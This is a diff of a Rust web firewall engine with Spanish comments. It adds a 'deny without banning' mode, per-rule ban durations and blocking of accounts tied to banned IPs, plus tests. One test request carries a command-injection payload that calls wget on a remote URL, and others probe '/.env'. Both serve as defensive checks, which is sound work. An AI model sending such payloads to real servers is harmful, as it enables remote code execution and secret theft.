@@ -26,8 +26,6 @@ use std::{
     sync::{Arc, Mutex, MutexGuard},
 };
 
-/// Cuánto se frena una IP que pasó el tope de peticiones.
-const FLOOD_BAN: u64 = 10 * MINUTE;
 /// Eventos por IP y minuto que se guardan: un escáner manda miles iguales.
 const EVENTS_PER_MINUTE: u32 = 20;
 /// Buscar rutas a ciegas: muchas distintas que no existen en este tiempo, y que sean más de la mitad de lo que pide.
@@ -96,7 +94,7 @@ struct Wander {
 
 /// Lo que vale para una petición: el archivo del proyecto, encima el panel y encima la ruta.
 struct Policy {
-    /// Del proyecto: con `Off` no se hace nada; sin `Block` nada se rechaza por bloqueo, exceso, origen o acceso
+    /// Del proyecto: con `Off` no se hace nada; sin `Block` ni `Deny` nada se rechaza por bloqueo, exceso, origen o acceso
     project: Mode,
     mode: Mode,
     body: Mode,
@@ -121,9 +119,21 @@ impl Policy {
         own.or(rules::default_mode(id)).unwrap_or(Mode::Block)
     }
 
-    /// ¿Se rechaza lo que encuentra esta regla, o solo se anota?
-    fn stops(&self, mode: Mode, rule: &Rule) -> bool {
-        mode == Mode::Block && self.rule(rule.id, &store::kind_name(rule.kind)) != Mode::Monitor
+    /// Qué se hace con lo que encuentra esta regla: lo más suave entre ella y `mode`.
+    fn act(&self, mode: Mode, rule: &Rule) -> Mode {
+        let both = [mode, self.rule(rule.id, &store::kind_name(rule.kind))];
+        if !both.iter().all(|m| m.stops()) {
+            Mode::Monitor
+        } else if both.contains(&Mode::Deny) {
+            Mode::Deny
+        } else {
+            Mode::Block
+        }
+    }
+
+    /// Lo del texto del cuerpo: su propio modo, si lo de la dirección detiene algo.
+    fn in_body(&self) -> Mode {
+        self.body.when(self.mode.stops())
     }
 
     fn applies(&self, rule: &'static Rule) -> bool {
@@ -139,14 +149,14 @@ pub struct Screen {
 impl Screen {
     /// Un archivo es lo que es: no espera a que el proyecto bloquee por el texto del cuerpo.
     fn mode(&self, hit: &Hit) -> Mode {
-        if hit.rule.kind != Kind::File && self.policy.body == Mode::Monitor {
-            return Mode::Monitor;
+        if hit.rule.kind != Kind::File {
+            return self.policy.in_body();
         }
-        self.policy.mode
+        Mode::Block.when(self.policy.mode.stops())
     }
 
     pub fn stops(&self, hit: &Hit) -> bool {
-        self.policy.stops(self.mode(hit), hit.rule)
+        self.policy.act(self.mode(hit), hit.rule).stops()
     }
 
     /// Lo que encuentra en estos pedazos; si algo se rechaza, eso.
@@ -172,20 +182,24 @@ impl Screen {
         first
     }
 
-    /// Lo que puede medir el cuerpo, en MB, y si se rechaza al pasarse.
-    pub fn most(&self) -> Option<(u32, bool)> {
+    /// Lo que puede medir el cuerpo, en MB, y qué se hace al pasarse.
+    pub fn most(&self) -> Option<(u32, Mode)> {
         let policy = &self.policy;
-        let blocks = policy.mode == Mode::Block;
+        let stop = policy.mode.stops();
         if policy.route.skip.iter().any(|k| k == rules::SIZE) {
             return None;
         }
+        let mode = policy.rule(rules::SIZE, rules::SIZE);
         if let Some(own) = policy.route.max_mb {
-            return Some((own, blocks));
+            // el de la ruta siempre detiene
+            let mode = if mode == Mode::Block {
+                mode
+            } else {
+                Mode::Deny
+            };
+            return Some((own, mode.when(stop)));
         }
-        match policy.rule(rules::SIZE, rules::SIZE) {
-            Mode::Off => None,
-            mode => Some((policy.max_mb, blocks && mode == Mode::Block)),
-        }
+        (mode != Mode::Off).then_some((policy.max_mb, mode.when(stop)))
     }
 
     /// Los archivos en base64 de un texto.
@@ -542,7 +556,7 @@ impl Engine {
         if policy.project == Mode::Off {
             return pass("clean");
         }
-        let stop = policy.project == Mode::Block;
+        let stop = policy.project.stops();
         // rechaza, o solo lo dice si el proyecto está en "solo registrar"
         let refuse = |verdict, tag| {
             self.store().count(app, stop, false);
@@ -587,8 +601,9 @@ impl Engine {
             if mode == Mode::Off {
                 continue;
             }
-            let deny = stop && mode == Mode::Block;
-            self.from(r, client, id, id, "ip", "", deny);
+            let act = mode.when(stop);
+            let deny = act.stops();
+            self.from(r, client, id, id, "ip", "", act);
             seen = Seen {
                 tag: "origin".into(),
                 kind: id.into(),
@@ -597,14 +612,14 @@ impl Engine {
                 ..Seen::plain("origin", deny)
             };
             if deny {
-                // sin bloquear la IP: es de quien la use en el momento
                 self.store().count(app, true, false);
                 return (Verdict::Deny, seen);
             }
         }
         if let Some(cc) = self.shut_out(r, &policy) {
-            let deny = stop && policy.rule(rules::COUNTRY, rules::COUNTRY) == Mode::Block;
-            self.from(r, client, rules::COUNTRY, rules::COUNTRY, "ip", &cc, deny);
+            let act = policy.rule(rules::COUNTRY, rules::COUNTRY).when(stop);
+            let deny = act.stops();
+            self.from(r, client, rules::COUNTRY, rules::COUNTRY, "ip", &cc, act);
             seen = Seen {
                 kind: rules::COUNTRY.into(),
                 rule: rules::COUNTRY.into(),
@@ -617,8 +632,9 @@ impl Engine {
             }
         }
         if let Some(name) = self.shut_network(r, &policy) {
-            let deny = stop && policy.rule(rules::NETWORK, rules::NETWORK) == Mode::Block;
-            self.from(r, client, rules::NETWORK, rules::NETWORK, "ip", &name, deny);
+            let act = policy.rule(rules::NETWORK, rules::NETWORK).when(stop);
+            let deny = act.stops();
+            self.from(r, client, rules::NETWORK, rules::NETWORK, "ip", &name, act);
             seen = Seen {
                 kind: rules::NETWORK.into(),
                 rule: rules::NETWORK.into(),
@@ -633,13 +649,14 @@ impl Engine {
         if let Some(bot) = bots::find(r.agent, r.headers, r.ip, &self.lists) {
             let mode = policy.rule(bot.id, bots::KIND);
             if mode != Mode::Off {
-                let deny = stop && bot.sure && mode == Mode::Block;
+                let act = mode.when(stop && bot.sure);
+                let deny = act.stops();
                 let sample = if r.app.private {
                     ""
                 } else {
                     &clip(r.agent, 120)
                 };
-                self.from(r, client, bot.id, bots::KIND, "agent", sample, deny);
+                self.from(r, client, bot.id, bots::KIND, "agent", sample, act);
                 seen = Seen {
                     kind: bots::KIND.into(),
                     rule: bot.id.into(),
@@ -667,15 +684,19 @@ impl Engine {
         let count = self.bump(app.clone(), client);
         if flood != Mode::Off {
             if count > policy.flood {
-                if stop && flood == Mode::Block {
+                let act = flood.when(stop);
+                if act == Mode::Block {
                     return self.flooded(r, client, policy.flood);
                 }
-                // sigue: pasarse del límite no puede apagar lo demás
                 if count == policy.flood + 1 {
                     let detail = too_many(policy.flood);
-                    let action = Action::Monitored;
+                    let action = action_of(act);
                     self.record(r, client, rules::FLOOD, "flood", "path", &detail, action);
                 }
+                if act == Mode::Deny {
+                    return refuse(Verdict::Wait, "flood");
+                }
+                // sigue: pasarse del límite no puede apagar lo demás
                 seen = Seen::plain("flood", false);
             }
         }
@@ -739,7 +760,8 @@ impl Engine {
                 account: Some(AccountBlock::key(block.by, &block.id)),
             });
         } else {
-            self.from(r, client, id, rules::IDENTITY, "account", sample, stop);
+            let act = Mode::Deny.when(stop);
+            self.from(r, client, id, rules::IDENTITY, "account", sample, act);
         }
         Some(Seen {
             kind: rules::IDENTITY.into(),
@@ -760,7 +782,7 @@ impl Engine {
         let kind = rules::IDENTITY;
         let on = |id: &str| {
             let mode = policy.rule(id, kind);
-            (mode != Mode::Off).then_some(stop && mode == Mode::Block)
+            (mode != Mode::Off).then_some(mode.when(stop))
         };
         let said = |id: &str, tag, sample: &str, deny| Seen {
             kind: kind.into(),
@@ -772,44 +794,27 @@ impl Engine {
             Session::Valid(account) => account,
             Session::Invalid(token) => {
                 let id = rules::TOKENS;
-                let deny = on(id)?;
+                let act = on(id)?;
                 let most = self.amount(&r.app.id, id);
-                if !self.many_tokens(r, client, *token, most) {
+                if !self.many_tokens(r, client, *token, most, act == Mode::Deny) {
                     return None;
                 }
                 let detail = format!("{most} tokens que no abren sesión en 5 minutos");
-                let action = if deny {
-                    Action::Blocked
-                } else {
-                    Action::Monitored
-                };
-                self.record(r, client, id, kind, "account", &detail, action);
-                if !deny {
+                self.from(r, client, id, kind, "account", &detail, act);
+                if !act.stops() {
                     return Some((Verdict::Pass, said(id, "flood", &detail, false)));
                 }
-                let at = now();
-                self.store().block(Block {
-                    net: client,
-                    rule: id.into(),
-                    kind: kind.into(),
-                    app: r.app.id.clone(),
-                    scope: Some(r.app.id.clone()),
-                    detail: detail.clone(),
-                    at,
-                    until: Some(at + FLOOD_BAN),
-                    hits: 1,
-                    account: None,
-                });
                 return Some((Verdict::Deny, said(id, "flood", &detail, true)));
             }
             _ => return None,
         };
         let mut seen = None;
         let id = rules::IDENTITY;
-        if let Some(deny) = on(id) {
+        if let Some(act) = on(id) {
+            let deny = act.stops();
             if let Some(reason) = &account.block {
                 let found = said(id, "closed", reason, deny);
-                self.from(r, client, id, kind, "account", &found.sample, deny);
+                self.from(r, client, id, kind, "account", &found.sample, act);
                 if deny {
                     return Some((Verdict::Deny, found));
                 }
@@ -821,13 +826,10 @@ impl Engine {
                 let count = self.bump(format!("{} {}", r.app.id, account.key()), everyone);
                 if count > limit {
                     let sample = format!("Más de {limit} por minuto en la cuenta");
-                    if count == limit + 1 {
-                        let action = if deny {
-                            Action::Denied
-                        } else {
-                            Action::Monitored
-                        };
-                        self.record(r, client, id, kind, "account", &sample, action);
+                    if act == Mode::Block {
+                        self.from(r, client, id, kind, "account", &sample, act);
+                    } else if count == limit + 1 {
+                        self.record(r, client, id, kind, "account", &sample, action_of(act));
                     }
                     let found = said(id, "flood", &sample, deny);
                     if deny {
@@ -839,8 +841,8 @@ impl Engine {
         }
         let high = account.who.risk.as_deref() == Some("high");
         let mut odd = vec![];
-        if high && let Some(deny) = on(rules::RISK) {
-            odd.push((rules::RISK, deny, account.who.risk_reasons.join(", ")));
+        if high && let Some(act) = on(rules::RISK) {
+            odd.push((rules::RISK, act, account.who.risk_reasons.join(", ")));
         }
         let (ips, countries) = (on(rules::IPS), on(rules::COUNTRIES));
         if (ips.is_some() || countries.is_some())
@@ -852,20 +854,21 @@ impl Engine {
             let most = self.amount(&r.app.id, rules::IPS);
             let far = self.amount(&r.app.id, rules::COUNTRIES);
             let (seats, away) = self.seats(&r.app.id, client, user, cc, most);
-            if let Some(deny) = countries
+            if let Some(act) = countries
                 && away.len() >= far
             {
-                odd.push((rules::COUNTRIES, deny, away.join(", ")));
+                odd.push((rules::COUNTRIES, act, away.join(", ")));
             }
-            if let Some(deny) = ips
+            if let Some(act) = ips
                 && seats > most
             {
-                odd.push((rules::IPS, deny, format!("Más de {most} IP en una hora")));
+                odd.push((rules::IPS, act, format!("Más de {most} IP en una hora")));
             }
         }
-        for (id, deny, sample) in odd {
+        for (id, act, sample) in odd {
+            let deny = act.stops();
             let found = said(id, "closed", &clip(&sample, 120), deny);
-            self.from(r, client, id, kind, "account", &found.sample, deny);
+            self.from(r, client, id, kind, "account", &found.sample, act);
             if deny {
                 return Some((Verdict::Deny, found));
             }
@@ -911,9 +914,10 @@ impl Engine {
                 }));
             }
         }
-        let deny = policy.project == Mode::Block && mode == Mode::Block;
+        let act = mode.when(policy.project.stops());
+        let deny = act.stops();
         let (id, kind) = (rules::RACE, rules::IDENTITY);
-        self.from(r, client, id, kind, "account", "", deny);
+        self.from(r, client, id, kind, "account", "", act);
         if deny {
             let mut store = self.store();
             let hour = store.state.traffic.entry(now() / HOUR).or_default();
@@ -931,17 +935,19 @@ impl Engine {
         ))
     }
 
-    /// ¿Esta IP ya probó demasiados tokens que no sirven?
-    fn many_tokens(&self, r: &Request, client: IpNet, token: u64, most: usize) -> bool {
+    /// ¿Esta IP ya probó demasiados tokens que no sirven? Con `keep` lo sigue siendo hasta que pasen los 5 minutos.
+    fn many_tokens(&self, r: &Request, client: IpNet, token: u64, most: usize, keep: bool) -> bool {
         let mut memory = lock(&self.memory);
         let key = (r.app.id.clone(), client);
         let (since, tokens) = memory.tokens.entry(key.clone()).or_default();
         if now() - *since > WANDER_WINDOW {
             (*since, *tokens) = (now(), HashSet::new());
         }
-        tokens.insert(token);
+        if tokens.len() < most {
+            tokens.insert(token);
+        }
         let many = tokens.len() >= most;
-        if many {
+        if many && !keep {
             memory.tokens.remove(&key);
         }
         many
@@ -1053,7 +1059,7 @@ impl Engine {
         request["bot"] = json!(bots::find(r.agent, r.headers, r.ip, &self.lists).map(|b| b.id));
         let mut seen = None;
         for said in self.scripts.run(&r.app.id, &set, which, &request) {
-            let stopped = said.act != Act::Log && policy.project == Mode::Block;
+            let stopped = said.act != Act::Log && policy.project.stops();
             let action = match said.act {
                 _ if !stopped => Action::Monitored,
                 Act::Ban => Action::Blocked,
@@ -1063,7 +1069,8 @@ impl Engine {
             let sample = if r.app.private { "" } else { &said.reason };
             self.record(r, client, &said.name, rules::CUSTOM, "code", sample, action);
             if action == Action::Blocked {
-                self.ban(r, client, &said.name, rules::CUSTOM, sample);
+                let detail = detail(r.uri, sample);
+                self.ban(r, client, &said.name, rules::CUSTOM, detail, false);
             }
             seen = Some(Seen {
                 kind: rules::CUSTOM.into(),
@@ -1119,27 +1126,66 @@ impl Engine {
         traffic.stopped += u64::from(stopped);
     }
 
-    /// Bloquea la IP en todos los proyectos: más tiempo si ya había pasado.
-    fn ban(&self, r: &Request, client: IpNet, rule: &str, kind: &str, sample: &str) {
-        let mut store = self.store();
+    /// Bloquea la IP lo que dura cada cosa (`rules::ban_days`): por un ataque, en todos los proyectos y más tiempo si ya
+    /// había pasado; por lo que cada proyecto decide, solo en él.
+    fn ban(&self, r: &Request, client: IpNet, rule: &str, kind: &str, detail: String, body: bool) {
+        let here = rules::is_policy(kind);
         let at = now();
-        let until = Some(at + store.next_ban(&client));
-        store.block(Block {
+        let until = rules::ban_days(rule, kind, body).map(|days| {
+            // un exceso puede ser una oficina entera: repetirlo no lo alarga
+            let plain = here || [rules::FLOOD, rules::SCAN].contains(&kind);
+            at + if plain {
+                days * DAY
+            } else {
+                self.store().next_ban(&client, days)
+            }
+        });
+        let block = Block {
             net: client,
             rule: rule.into(),
             kind: kind.into(),
             app: r.app.id.clone(),
-            scope: None,
-            detail: detail(r.uri, sample),
+            scope: here.then(|| r.app.id.clone()),
+            detail,
             at,
             until,
             hits: 1,
             account: None,
-        });
+        };
+        self.block(block, self.who(r).map(|who| (&*r.app.id, who)));
+    }
+
+    /// Bloquea una IP o un rango, y con ella las cuentas que la han usado en 30 días donde ya no puede entrar. `now` es la
+    /// de esta petición, que todavía no se ha anotado.
+    pub fn block(&self, block: Block, now: Option<(&str, Arc<Who>)>) {
+        let single = ip::is_single(&block.net).then(|| ip::show(&block.net));
+        let inside = |ip: &String| ip::parse_net(ip).is_some_and(|n| block.net.contains(&n));
+        let mut found: Vec<(String, Who)> = vec![];
+        {
+            let stats = self.stats();
+            let apps = self.config.apps.iter().filter(|a| {
+                a.identity.is_some() && block.scope.as_ref().is_none_or(|scope| *scope == a.id)
+            });
+            for app in apps {
+                let people = stats.accounts.of(&app.id);
+                let mine = people.filter(|p| match &single {
+                    Some(one) => p.ips.contains_key(one),
+                    None => p.ips.keys().any(inside),
+                });
+                found.extend(mine.map(|p| (app.id.clone(), p.who.clone())));
+            }
+        }
+        found.extend(now.map(|(app, who)| (app.to_string(), (*who).clone())));
+        let (net, until) = (block.net, block.until);
+        let mut store = self.store();
+        store.block(block);
+        for (app, who) in found {
+            store.shut_with(&app, &who, net, until);
+        }
     }
 
     /// Registra una visita desde Tor, una VPN, un país o un bot, una vez por hora e IP. Lo de una cuenta, una vez por
-    /// cuenta: desde cien IP sigue siendo lo mismo.
+    /// cuenta: desde cien IP sigue siendo lo mismo. Con `Mode::Block` además bloquea la IP, y eso se anota siempre.
     #[allow(clippy::too_many_arguments)]
     fn from(
         &self,
@@ -1149,7 +1195,7 @@ impl Engine {
         kind: &str,
         part: &str,
         sample: &str,
-        denied: bool,
+        act: Mode,
     ) {
         let hour = now() / HOUR;
         let account = r.session.account().filter(|_| kind == rules::IDENTITY);
@@ -1161,15 +1207,13 @@ impl Engine {
             },
         );
         let key = (r.app.id.clone(), id, who);
-        if lock(&self.memory).origins.insert(key, hour) == Some(hour) {
+        if lock(&self.memory).origins.insert(key, hour) == Some(hour) && act != Mode::Block {
             return;
         }
-        let action = if denied {
-            Action::Denied
-        } else {
-            Action::Monitored
-        };
-        self.record(r, client, id, kind, part, sample, action);
+        self.record(r, client, id, kind, part, sample, action_of(act));
+        if act == Mode::Block {
+            self.ban(r, client, id, kind, detail(r.uri, sample), false);
+        }
     }
 
     /// Con el cuerpo. `check` ya contó la petición. `None` = nada que decir.
@@ -1182,12 +1226,7 @@ impl Engine {
             return None;
         }
         let hit = rules::inspect_body(body, form, &|rule| policy.applies(rule))?;
-        let mode = if policy.body == Mode::Monitor {
-            Mode::Monitor
-        } else {
-            policy.mode
-        };
-        Some(self.caught(r, client, mode, &policy, hit))
+        Some(self.caught(r, client, policy.in_body(), &policy, hit))
     }
 
     /// Cómo se revisa lo que sube esta petición. `None` = no se revisa.
@@ -1203,11 +1242,12 @@ impl Engine {
         self.caught(r, ip::client_net(r.ip), mode, &screen.policy, hit)
     }
 
-    /// Un cuerpo de más de `most` MB. No bloquea la IP: casi siempre es alguien con un video.
-    pub fn too_big(&self, r: &Request, most: u32, deny: bool) -> (Verdict, Seen) {
+    /// Un cuerpo de más de `most` MB. Casi siempre es alguien con un video.
+    pub fn too_big(&self, r: &Request, most: u32, act: Mode) -> (Verdict, Seen) {
+        let deny = act.stops();
         let sample = format!("Más de {most} MB");
         let client = ip::client_net(r.ip);
-        self.from(r, client, rules::SIZE, rules::SIZE, "body", &sample, deny);
+        self.from(r, client, rules::SIZE, rules::SIZE, "body", &sample, act);
         if deny {
             let mut store = self.store();
             let hour = store.state.traffic.entry(now() / HOUR).or_default();
@@ -1314,7 +1354,8 @@ impl Engine {
         if policy.project == Mode::Off || mode == Mode::Off || self.is_friend(r, &client) {
             return;
         }
-        let block = policy.project == Mode::Block && mode == Mode::Block;
+        // la respuesta ya salió: aquí no hay qué rechazar
+        let block = policy.project.stops() && mode == Mode::Block;
         let action = if block {
             Action::Blocked
         } else {
@@ -1324,19 +1365,7 @@ impl Engine {
         self.record(r, client, rules::SCAN, rules::SCAN, "path", &detail, action);
         self.found_late(&r.app.id, false);
         if block {
-            let at = now();
-            self.store().block(Block {
-                net: client,
-                rule: rules::SCAN.into(),
-                kind: rules::SCAN.into(),
-                app: r.app.id.clone(),
-                scope: None,
-                detail,
-                at,
-                until: Some(at + FLOOD_BAN),
-                hits: 1,
-                account: None,
-            });
+            self.ban(r, client, rules::SCAN, rules::SCAN, detail, false);
         }
     }
 
@@ -1394,21 +1423,8 @@ impl Engine {
         let detail = too_many(limit);
         let action = Action::Blocked;
         self.record(r, client, rules::FLOOD, "flood", "path", &detail, action);
-        let mut store = self.store();
-        store.count(&r.app.id, true, true);
-        let at = now();
-        store.block(Block {
-            net: client,
-            rule: rules::FLOOD.into(),
-            kind: rules::FLOOD.into(),
-            app: r.app.id.clone(),
-            scope: None,
-            detail,
-            at,
-            until: Some(at + FLOOD_BAN),
-            hits: 1,
-            account: None,
-        });
+        self.store().count(&r.app.id, true, true);
+        self.ban(r, client, rules::FLOOD, rules::FLOOD, detail, false);
         (Verdict::Slow, Seen::plain("flood", true))
     }
 
@@ -1422,12 +1438,10 @@ impl Engine {
     ) -> (Verdict, Seen) {
         let rule = hit.rule;
         let from_body = hit.part == rules::Part::Body;
-        let monitored = !policy.stops(mode, rule);
-        let action = if monitored {
-            Action::Monitored
-        } else if rule.kind == Kind::Encoded {
-            // es un dato mal escrito: se rechaza, pero no dice que la IP ataque
-            Action::Denied
+        let act = policy.act(mode, rule);
+        let monitored = !act.stops();
+        let action = if act != Mode::Block {
+            action_of(act)
         } else if self.strike(&r.app.id, client, from_body, rule.instant) {
             Action::Blocked
         } else {
@@ -1448,7 +1462,8 @@ impl Engine {
             self.store().count(&r.app.id, !monitored, true);
         }
         if action == Action::Blocked {
-            self.ban(r, client, rule.id, &kind, &hit.sample);
+            let detail = detail(r.uri, &hit.sample);
+            self.ban(r, client, rule.id, &kind, detail, from_body);
         }
         let verdict = if monitored {
             Verdict::Pass
@@ -1527,6 +1542,14 @@ impl Engine {
             action,
             who: self.who(r),
         });
+    }
+}
+
+fn action_of(act: Mode) -> Action {
+    match act {
+        Mode::Block => Action::Blocked,
+        Mode::Deny => Action::Denied,
+        Mode::Monitor | Mode::Off => Action::Monitored,
     }
 }
 
@@ -1691,13 +1714,14 @@ pub mod tests {
         )
         .unwrap();
         e.lists.refresh();
+        set_rule(&e, "tor", Mode::Deny);
         for _ in 0..3 {
             assert_eq!(go(&e, "6.6.6.6", "/"), Verdict::Deny);
             assert_eq!(go(&e, "7.7.1.2", "/"), Verdict::Pass);
         }
         assert!(e.store().state.blocks.is_empty());
         assert_eq!(e.store().events.len(), 2);
-        set_rule(&e, "vpn", Mode::Block);
+        set_rule(&e, "vpn", Mode::Deny);
         for ip in ["7.7.1.2", "2001:db8::1"] {
             assert_eq!(go(&e, ip, "/"), Verdict::Deny);
         }
@@ -1708,6 +1732,153 @@ pub mod tests {
         assert_eq!(go(&e, "6.6.6.6", "/webhook/x"), Verdict::Deny);
         set_rule(&e, "tor", Mode::Off);
         assert_eq!(go(&e, "6.6.6.6", "/"), Verdict::Pass);
+        assert!(e.store().state.blocks.is_empty());
+
+        // en "Bloquear" cae la IP, aunque ya no esté en la lista: 7 días y solo en este proyecto
+        set_rule(&e, "tor", Mode::Block);
+        assert_eq!(go(&e, "6.6.6.6", "/"), Verdict::Deny);
+        set_rule(&e, "tor", Mode::Off);
+        assert_eq!(go(&e, "6.6.6.6", "/"), Verdict::Deny);
+        let block = e.store().state.blocks[0].clone();
+        assert_eq!((&*block.rule, block.scope.as_deref()), ("tor", Some("a")));
+        assert_eq!(block.until, Some(block.at + 7 * DAY));
+        // el proyecto en "solo registrar" no bloquea a nadie
+        set_rule(&e, "vpn", Mode::Block);
+        e.store().state.apps.get_mut("a").unwrap().mode = Some(Mode::Monitor);
+        assert_eq!(go(&e, "7.7.1.2", "/"), Verdict::Pass);
+        assert_eq!(e.store().state.blocks.len(), 1);
+    }
+
+    #[test]
+    fn rechazar_no_bloquea_la_ip() {
+        let e = engine("");
+        let id = rules::inspect("/.env", "x", &|_| true).unwrap().rule.id;
+        set_rule(&e, id, Mode::Deny);
+        for _ in 0..5 {
+            assert_eq!(go(&e, "1.1.1.1", "/.env"), Verdict::Deny);
+        }
+        assert_eq!(go(&e, "1.1.1.1", "/"), Verdict::Pass);
+        // el exceso: solo espera
+        let e = engine("flood_per_minute=2");
+        set_rule(&e, "flood", Mode::Deny);
+        go(&e, "1.1.1.1", "/");
+        go(&e, "1.1.1.1", "/");
+        assert_eq!(go(&e, "1.1.1.1", "/"), Verdict::Wait);
+        assert!(e.store().state.blocks.is_empty());
+        // todo el proyecto en "Rechazar"
+        let e = engine("mode='deny'");
+        assert_eq!(go(&e, "1.1.1.1", "/.env"), Verdict::Deny);
+        assert_eq!(go(&e, "1.1.1.1", "/"), Verdict::Pass);
+    }
+
+    #[test]
+    fn cada_cosa_bloquea_lo_suyo() {
+        let e = engine("");
+        let lasts = |ip: &str, uri: &str| {
+            go(&e, ip, uri);
+            let store = e.store();
+            let b = store.state.blocks.last().unwrap();
+            assert_eq!(b.net, ip::parse_net(ip).unwrap());
+            b.until.map(|u| (u - b.at) / DAY)
+        };
+        assert_eq!(lasts("1.1.1.1", "/.env"), Some(7));
+        assert_eq!(lasts("1.1.1.2", "/?q=1;wget%20http://x.co/a"), None);
+        // quien vuelve a caer sube un escalón
+        let net = ip::parse_net("1.1.1.1").unwrap();
+        e.store().unblock(&net, "a");
+        assert_eq!(lasts("1.1.1.1", "/.env"), Some(30));
+        // en un cuerpo cabe código pegado en un chat
+        assert_eq!(rules::ban_days("x", "rce", true), Some(1));
+    }
+
+    #[test]
+    fn la_ip_bloqueada_deja_por_fuera_sus_cuentas() {
+        let e = engine(
+            "upstream=1\n[apps.identity]\npath='/who'\n[[apps]]\nid='b'\nname='B'\nhosts=['c.co']",
+        );
+        let who = |user: Option<&str>, customer: &str| Who {
+            user_id: user.map(Into::into),
+            customer_id: Some(customer.into()),
+            ..Who::default()
+        };
+        let (ana, tienda, lejos, amiga) = (
+            who(Some("ana"), "c1"),
+            who(None, "c2"),
+            who(Some("luis"), "c1"),
+            who(Some("eva"), "c3"),
+        );
+        for (who, ip) in [
+            (&ana, "1.1.1.1"),
+            (&tienda, "1.1.1.1"),
+            (&lejos, "2.2.2.2"),
+            (&amiga, "1.1.1.1"),
+        ] {
+            let visit = crate::accounts::Visit {
+                who,
+                ip,
+                route: None,
+                device: "",
+                stopped: false,
+                failed: false,
+            };
+            e.stats().accounts.visit("a", &visit);
+        }
+        e.store().trust_account(store::AccountTrust {
+            app: "a".into(),
+            by: crate::accounts::By::User,
+            id: "eva".into(),
+            name: None,
+            note: String::new(),
+            at: 0,
+        });
+        let out = |who: &Who| e.store().account_block("a", who).is_some();
+        go(&e, "1.1.1.1", "/.env");
+        assert!(out(&ana) && out(&tienda));
+        // ni quien usa otra IP, aunque sea del mismo cliente, ni la de confianza
+        assert!(!out(&lejos) && !out(&amiga));
+        let net = ip::parse_net("1.1.1.1").unwrap();
+        e.store().unblock(&net, "a");
+        assert!(!out(&ana) && !out(&tienda));
+        // la que se bloqueó a mano sigue por fuera al quitar la IP
+        e.store().block_account(AccountBlock {
+            app: "a".into(),
+            by: crate::accounts::By::User,
+            id: "ana".into(),
+            name: None,
+            note: String::new(),
+            at: 0,
+            until: None,
+            ips: false,
+            hits: 0,
+            nets: vec![],
+        });
+        go(&e, "1.1.1.1", "/.env");
+        assert!(out(&tienda));
+        e.store().unblock(&net, "a");
+        assert!(out(&ana) && !out(&tienda));
+    }
+
+    #[test]
+    fn lo_que_solo_rechazaba_sigue_igual_al_actualizar() {
+        let e = engine("");
+        for id in ["vpn", "country", "tor", "account-tokens", "flood"] {
+            set_rule(&e, id, Mode::Block);
+        }
+        e.store().state.split = false;
+        e.store().touch();
+        let unsaved = e.store().take_unsaved();
+        unsaved.save().unwrap();
+        let again = Store::open(&e.config.data_dir).unwrap();
+        let modes = &again.state.apps["a"].rules;
+        for (id, mode) in [
+            ("vpn", Mode::Deny),
+            ("country", Mode::Deny),
+            ("tor", Mode::Block),
+            ("account-tokens", Mode::Block),
+            ("flood", Mode::Block),
+        ] {
+            assert_eq!(modes[id], mode, "{id}");
+        }
     }
 
     #[test]
